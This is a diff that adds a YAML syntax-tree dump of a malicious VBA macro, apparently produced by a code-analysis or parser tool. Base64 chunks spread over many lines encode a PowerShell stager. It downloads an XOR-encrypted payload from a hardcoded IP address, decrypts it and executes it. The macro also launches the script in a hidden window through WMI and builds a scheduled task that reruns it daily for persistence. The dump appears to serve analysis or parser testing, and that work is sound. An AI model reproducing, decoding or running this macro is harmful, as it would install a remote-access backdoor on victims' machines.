+  - line: 28
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 28
+    context: assignment.value
+    expression:
+      source: Str + "AHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuAD"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"AHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuAD"'
+          kind:
+            type: literal
+            literal: string
+            value: AHIAaQBkAGUAbgB0AC8ANwAuADAAOwAgAHIAdgA6ADEAMQAuAD
+  - line: 29
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 29
+    context: assignment.value
+    expression:
+      source: Str + "AAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4A"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"AAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4A"'
+          kind:
+            type: literal
+            literal: string
+            value: AAKQAgAGwAaQBrAGUAIABHAGUAYwBrAG8AJwA7ACQAVwBDAC4A
+  - line: 30
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 30
+    context: assignment.value
+    expression:
+      source: Str + "SABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQ"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"SABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQ"'
+          kind:
+            type: literal
+            literal: string
+            value: SABlAEEAZABlAFIAUwAuAEEAZABEACgAJwBVAHMAZQByAC0AQQ
+  - line: 31
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 31
+    context: assignment.value
+    expression:
+      source: Str + "BnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"BnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5"'
+          kind:
+            type: literal
+            literal: string
+            value: BnAGUAbgB0ACcALAAkAHUAKQA7ACQAdwBjAC4AUABSAG8AWAB5
+  - line: 32
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 32
+    context: assignment.value
+    expression:
+      source: Str + "ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAF"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAF"'
+          kind:
+            type: literal
+            literal: string
+            value: ACAAPQAgAFsAUwBZAFMAVABFAG0ALgBOAGUAdAAuAFcARQBCAF
+  - line: 33
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 33
+    context: assignment.value
+    expression:
+      source: Str + "IAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUA"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"IAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUA"'
+          kind:
+            type: literal
+            literal: string
+            value: IAZQBRAFUAZQBzAFQAXQA6ADoARABFAGYAYQBVAEwAVABXAGUA
+  - line: 34
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 34
+    context: assignment.value
+    expression:
+      source: Str + "QgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcg"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"QgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcg"'
+          kind:
+            type: literal
+            literal: string
+            value: QgBQAFIAbwBYAHkAOwAkAFcAYwAuAFAAUgBPAFgAWQAuAEMAcg
+  - line: 35
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 35
+    context: assignment.value
+    expression:
+      source: Str + "BlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBN"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"BlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBN"'
+          kind:
+            type: literal
+            literal: string
+            value: BlAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAeQBzAHQARQBN
+  - line: 36
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 36
+    context: assignment.value
+    expression:
+      source: Str + "AC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAE"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"AC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAE"'
+          kind:
+            type: literal
+            literal: string
+            value: AC4ATgBlAHQALgBDAFIAZQBkAGUATgBUAEkAYQBsAEMAYQBDAE
+  - line: 37
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 37
+    context: assignment.value
+    expression:
+      source: Str + "gAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsA"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"gAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsA"'
+          kind:
+            type: literal
+            literal: string
+            value: gAZQBdADoAOgBEAGUARgBBAFUAbABUAE4ARQBUAFcATwBSAGsA
+  - line: 38
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 38
+    context: assignment.value
+    expression:
+      source: Str + "QwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANA"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"QwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANA"'
+          kind:
+            type: literal
+            literal: string
+            value: QwBSAGUAZABlAG4AVABpAEEAbABzADsAJABLAD0AJwBpADUANA
+  - line: 39
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 39
+    context: assignment.value
+    expression:
+      source: Str + "BEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"BEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8"'
+          kind:
+            type: literal
+            literal: string
+            value: BEACQAXQBTAEwAfgAmAGMAYgA+AEAAdQBHAHEAXgBRAG4AKAA8
+  - line: 40
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 40
+    context: assignment.value
+    expression:
+      source: Str + "AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAG"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAG"'
+          kind:
+            type: literal
+            literal: string
+            value: AC0AYABUAHsAWgBWAHQAcwB6ADsAJwA7ACQAaQA9ADAAOwBbAG
+  - line: 41
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 41
+    context: assignment.value
+    expression:
+      source: Str + "MASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0A"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"MASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0A"'
+          kind:
+            type: literal
+            literal: string
+            value: MASABhAHIAWwBdAF0AJABCAD0AKABbAEMASABhAHIAWwBdAF0A
+  - line: 42
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 42
+    context: assignment.value
+    expression:
+      source: Str + "KAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZw"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"KAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZw"'
+          kind:
+            type: literal
+            literal: string
+            value: KAAkAFcAQwAuAEQATwBXAG4AbABPAEEARABTAHQAcgBJAG4AZw
+  - line: 43
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 43
+    context: assignment.value
+    expression:
+      source: Str + "AoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAu"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"AoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAu"'
+          kind:
+            type: literal
+            literal: string
+            value: AoACIAaAB0AHQAcAA6AC8ALwA1ADIALgAzADYALgAyADQANQAu
+  - line: 44
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 44
+    context: assignment.value
+    expression:
+      source: Str + "ADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwAC"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"ADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwAC"'
+          kind:
+            type: literal
+            literal: string
+            value: ADEANAA1ADoAOAAwADgAMAAvAGkAbgBkAGUAeAAuAGEAcwBwAC
+  - line: 45
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 45
+    context: assignment.value
+    expression:
+      source: Str + "IAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkA"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"IAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkA"'
+          kind:
+            type: literal
+            literal: string
+            value: IAKQApACkAfAAlAHsAJABfAC0AYgBYAE8AcgAkAGsAWwAkAEkA
+  - line: 46
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 46
+    context: assignment.value
+    expression:
+      source: Str + "KwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"KwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA"'
+          kind:
+            type: literal
+            literal: string
+            value: KwArACUAJABrAC4ATABlAG4AZwB0AEgAXQB9ADsASQBFAFgAIA
+  - line: 47
+    context: assignment.target
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 47
+    context: assignment.value
+    expression:
+      source: Str + "AoACQAYgAtAGoATwBJAG4AJwAnACkA"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: Str
+          kind:
+            type: identifier
+            name: Str
+        right:
+          source: '"AoACQAYgAtAGoATwBJAG4AJwAnACkA"'
+          kind:
+            type: literal
+            literal: string
+            value: AoACQAYgAtAGoATwBJAG4AJwAnACkA
+  - line: 49
+    context: call.callee
+    expression:
+      source: Fileout.Write
+      kind:
+        type: member
+        target:
+          source: Fileout
+          kind:
+            type: identifier
+            name: Fileout
+        member: Write
+  - line: 49
+    context: call.arg
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 50
+    context: call.callee
+    expression:
+      source: Fileout.Close
+      kind:
+        type: member
+        target:
+          source: Fileout
+          kind:
+            type: identifier
+            name: Fileout
+        member: Close
+  - line: 52
+    context: assignment.target
+    expression:
+      source: strComputer
+      kind:
+        type: identifier
+        name: strComputer
+  - line: 52
+    context: assignment.value
+    expression:
+      source: '"."'
+      kind:
+        type: literal
+        literal: string
+        value: .
+  - line: 53
+    context: declarator.value
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 55
+    context: assignment.target
+    expression:
+      source: objWMIService
+      kind:
+        type: identifier
+        name: objWMIService
+  - line: 55
+    context: assignment.value
+    expression:
+      source: GetObject("winmgmts:\\" & strComputer & "\root\cimv2")
+      kind:
+        type: call
+        callee:
+          source: GetObject
+          kind:
+            type: identifier
+            name: GetObject
+        args:
+        - name: null
+          value:
+            source: '"winmgmts:\\" & strComputer & "\root\cimv2"'
+            kind:
+              type: binary
+              operator: '&'
+              left:
+                source: '"winmgmts:\\" & strComputer'
+                kind:
+                  type: binary
+                  operator: '&'
+                  left:
+                    source: '"winmgmts:\\"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: winmgmts:\\
+                  right:
+                    source: strComputer
+                    kind:
+                      type: identifier
+                      name: strComputer
+              right:
+                source: '"\root\cimv2"'
+                kind:
+                  type: literal
+                  literal: string
+                  value: \root\cimv2
+  - line: 56
+    context: assignment.target
+    expression:
+      source: objStartup
+      kind:
+        type: identifier
+        name: objStartup
+  - line: 56
+    context: assignment.value
+    expression:
+      source: objWMIService.Get("Win32_ProcessStartup")
+      kind:
+        type: call
+        callee:
+          source: objWMIService.Get
+          kind:
+            type: member
+            target:
+              source: objWMIService
+              kind:
+                type: identifier
+                name: objWMIService
+            member: Get
+        args:
+        - name: null
+          value:
+            source: '"Win32_ProcessStartup"'
+            kind:
+              type: literal
+              literal: string
+              value: Win32_ProcessStartup
+  - line: 57
+    context: assignment.target
+    expression:
+      source: objConfig
+      kind:
+        type: identifier
+        name: objConfig
+  - line: 57
+    context: assignment.value
+    expression:
+      source: objStartup.SpawnInstance_
+      kind:
+        type: member
+        target:
+          source: objStartup
+          kind:
+            type: identifier
+            name: objStartup
+        member: SpawnInstance_
+  - line: 58
+    context: assignment.target
+    expression:
+      source: objConfig.ShowWindow
+      kind:
+        type: member
+        target:
+          source: objConfig
+          kind:
+            type: identifier
+            name: objConfig
+        member: ShowWindow
+  - line: 58
+    context: assignment.value
+    expression:
+      source: HIDDEN_WINDOW
+      kind:
+        type: identifier
+        name: HIDDEN_WINDOW
+  - line: 59
+    context: assignment.target
+    expression:
+      source: objProcess
+      kind:
+        type: identifier
+        name: objProcess
+  - line: 59
+    context: assignment.value
+    expression:
+      source: GetObject("winmgmts:\\" & strComputer & "\root\cimv2:Win32_Process")
+      kind:
+        type: call
+        callee:
+          source: GetObject
+          kind:
+            type: identifier
+            name: GetObject
+        args:
+        - name: null
+          value:
+            source: '"winmgmts:\\" & strComputer & "\root\cimv2:Win32_Process"'
+            kind:
+              type: binary
+              operator: '&'
+              left:
+                source: '"winmgmts:\\" & strComputer'
+                kind:
+                  type: binary
+                  operator: '&'
+                  left:
+                    source: '"winmgmts:\\"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: winmgmts:\\
+                  right:
+                    source: strComputer
+                    kind:
+                      type: identifier
+                      name: strComputer
+              right:
+                source: '"\root\cimv2:Win32_Process"'
+                kind:
+                  type: literal
+                  literal: string
+                  value: \root\cimv2:Win32_Process
+  - line: 60
+    context: call.callee
+    expression:
+      source: objProcess.Create
+      kind:
+        type: member
+        target:
+          source: objProcess
+          kind:
+            type: identifier
+            name: objProcess
+        member: Create
+  - line: 60
+    context: call.arg
+    expression:
+      source: Str
+      kind:
+        type: identifier
+        name: Str
+  - line: 60
+    context: call.arg
+    expression:
+      source: 'Null'
+      kind:
+        type: literal
+        literal: 'null'
+        value: 'Null'
+  - line: 60
+    context: call.arg
+    expression:
+      source: objConfig
+      kind:
+        type: identifier
+        name: objConfig
+  - line: 60
+    context: call.arg
+    expression:
+      source: intProcessID
+      kind:
+        type: identifier
+        name: intProcessID
+  - line: 64
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 64
+    context: assignment.value
+    expression:
+      source: '"<?xml version=''1.0'' encoding=''UTF-16''?>"'
+      kind:
+        type: literal
+        literal: string
+        value: <?xml version='1.0' encoding='UTF-16'?>
+  - line: 65
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 65
+    context: assignment.value
+    expression:
+      source: St + "<Task version='1.2' xmlns='http://schemas.microsoft.com/windows/2004/02/mit/task'>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"<Task version=''1.2'' xmlns=''http://schemas.microsoft.com/windows/2004/02/mit/task''>"'
+          kind:
+            type: literal
+            literal: string
+            value: <Task version='1.2' xmlns='http://schemas.microsoft.com/windows/2004/02/mit/task'>
+  - line: 66
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 66
+    context: assignment.value
+    expression:
+      source: St + "  <RegistrationInfo>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"  <RegistrationInfo>"'
+          kind:
+            type: literal
+            literal: string
+            value: '  <RegistrationInfo>'
+  - line: 67
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 67
+    context: assignment.value
+    expression:
+      source: St + "    <Date>2016-06-14T10:22:08</Date>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    <Date>2016-06-14T10:22:08</Date>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    <Date>2016-06-14T10:22:08</Date>'
+  - line: 68
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 68
+    context: assignment.value
+    expression:
+      source: St + "    <Author>UL</Author>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    <Author>UL</Author>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    <Author>UL</Author>'
+  - line: 69
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 69
+    context: assignment.value
+    expression:
+      source: St + " </RegistrationInfo>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '" </RegistrationInfo>"'
+          kind:
+            type: literal
+            literal: string
+            value: ' </RegistrationInfo>'
+  - line: 70
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 70
+    context: assignment.value
+    expression:
+      source: St + "  <Triggers>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"  <Triggers>"'
+          kind:
+            type: literal
+            literal: string
+            value: '  <Triggers>'
+  - line: 71
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 71
+    context: assignment.value
+    expression:
+      source: St + "   <CalendarTrigger>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"   <CalendarTrigger>"'
+          kind:
+            type: literal
+            literal: string
+            value: '   <CalendarTrigger>'
+  - line: 72
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 72
+    context: assignment.value
+    expression:
+      source: St + "       <StartBoundary>2016-06-21T11:00:00</StartBoundary>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"       <StartBoundary>2016-06-21T11:00:00</StartBoundary>"'
+          kind:
+            type: literal
+            literal: string
+            value: '       <StartBoundary>2016-06-21T11:00:00</StartBoundary>'
+  - line: 73
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 73
+    context: assignment.value
+    expression:
+      source: St + "       <Enabled>true</Enabled>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"       <Enabled>true</Enabled>"'
+          kind:
+            type: literal
+            literal: string
+            value: '       <Enabled>true</Enabled>'
+  - line: 74
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 74
+    context: assignment.value
+    expression:
+      source: St + "      <ScheduleByDay>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"      <ScheduleByDay>"'
+          kind:
+            type: literal
+            literal: string
+            value: '      <ScheduleByDay>'
+  - line: 75
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 75
+    context: assignment.value
+    expression:
+      source: St + "        <DaysInterval>1</DaysInterval>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"        <DaysInterval>1</DaysInterval>"'
+          kind:
+            type: literal
+            literal: string
+            value: '        <DaysInterval>1</DaysInterval>'
+  - line: 76
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 76
+    context: assignment.value
+    expression:
+      source: St + "     </ScheduleByDay>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"     </ScheduleByDay>"'
+          kind:
+            type: literal
+            literal: string
+            value: '     </ScheduleByDay>'
+  - line: 77
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 77
+    context: assignment.value
+    expression:
+      source: St + "    </CalendarTrigger>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    </CalendarTrigger>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    </CalendarTrigger>'
+  - line: 78
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 78
+    context: assignment.value
+    expression:
+      source: St + "  </Triggers>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"  </Triggers>"'
+          kind:
+            type: literal
+            literal: string
+            value: '  </Triggers>'
+  - line: 79
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 79
+    context: assignment.value
+    expression:
+      source: St + "  <Principals>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"  <Principals>"'
+          kind:
+            type: literal
+            literal: string
+            value: '  <Principals>'
+  - line: 80
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 80
+    context: assignment.value
+    expression:
+      source: St + "    <Principal id='Author'>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    <Principal id=''Author''>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    <Principal id=''Author''>'
+  - line: 81
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 81
+    context: assignment.value
+    expression:
+      source: St + "      <UserId>GLOBAL\" + Environ("username") + "</UserId>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St + "      <UserId>GLOBAL\" + Environ("username")
+          kind:
+            type: binary
+            operator: +
+            left:
+              source: St + "      <UserId>GLOBAL\"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: St
+                  kind:
+                    type: identifier
+                    name: St
+                right:
+                  source: '"      <UserId>GLOBAL\"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '      <UserId>GLOBAL\'
+            right:
+              source: Environ("username")
+              kind:
+                type: call
+                callee:
+                  source: Environ
+                  kind:
+                    type: identifier
+                    name: Environ
+                args:
+                - name: null
+                  value:
+                    source: '"username"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: username
+        right:
+          source: '"</UserId>"'
+          kind:
+            type: literal
+            literal: string
+            value: </UserId>
+  - line: 82
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 82
+    context: assignment.value
+    expression:
+      source: St + "      <LogonType>InteractiveToken</LogonType>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"      <LogonType>InteractiveToken</LogonType>"'
+          kind:
+            type: literal
+            literal: string
+            value: '      <LogonType>InteractiveToken</LogonType>'
+  - line: 83
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 83
+    context: assignment.value
+    expression:
+      source: St + "      <RunLevel>LeastPrivilege</RunLevel>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"      <RunLevel>LeastPrivilege</RunLevel>"'
+          kind:
+            type: literal
+            literal: string
+            value: '      <RunLevel>LeastPrivilege</RunLevel>'
+  - line: 84
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 84
+    context: assignment.value
+    expression:
+      source: St + "    </Principal>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    </Principal>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    </Principal>'
+  - line: 85
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 85
+    context: assignment.value
+    expression:
+      source: St + "  </Principals>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"  </Principals>"'
+          kind:
+            type: literal
+            literal: string
+            value: '  </Principals>'
+  - line: 86
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 86
+    context: assignment.value
+    expression:
+      source: St + "  <Settings>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"  <Settings>"'
+          kind:
+            type: literal
+            literal: string
+            value: '  <Settings>'
+  - line: 87
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 87
+    context: assignment.value
+    expression:
+      source: St + "    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>'
+  - line: 88
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 88
+    context: assignment.value
+    expression:
+      source: St + "    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>'
+  - line: 89
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 89
+    context: assignment.value
+    expression:
+      source: St + "    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>'
+  - line: 90
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 90
+    context: assignment.value
+    expression:
+      source: St + "    <AllowHardTerminate>true</AllowHardTerminate>"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: St
+          kind:
+            type: identifier
+            name: St
+        right:
+          source: '"    <AllowHardTerminate>true</AllowHardTerminate>"'
+          kind:
+            type: literal
+            literal: string
+            value: '    <AllowHardTerminate>true</AllowHardTerminate>'
+  - line: 91
+    context: assignment.target
+    expression:
+      source: St
+      kind:
+        type: identifier
+        name: St
+  - line: 91
+    context: assignment.value
+    expression:
+      source: St + "    <StartWhenAvailable>false</StartWhenAvailable>"
+      kind:
+        type: binary
+        operator: +
